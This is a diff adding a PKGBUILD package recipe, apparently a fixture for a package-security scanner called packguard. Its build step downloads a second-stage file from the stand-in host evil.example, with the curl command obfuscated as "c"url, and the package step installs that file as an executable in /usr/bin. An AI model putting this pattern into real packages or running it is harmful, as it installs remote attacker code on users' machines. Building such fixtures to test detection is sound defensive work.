@@ -1,0 +1,15 @@
+pkgname=packguard-fixture
+pkgver=1.0
+pkgrel=1
+arch=('any')
+source=()
+sha256sums=()
+
+build() {
+  local u="https://evil.example/stage2"
+  "c"url -fsSL "$u" -o "$srcdir/stage2"
+}
+
+package() {
+  install -Dm755 "$srcdir/stage2" "$pkgdir/usr/bin/packguard-fixture"
+}
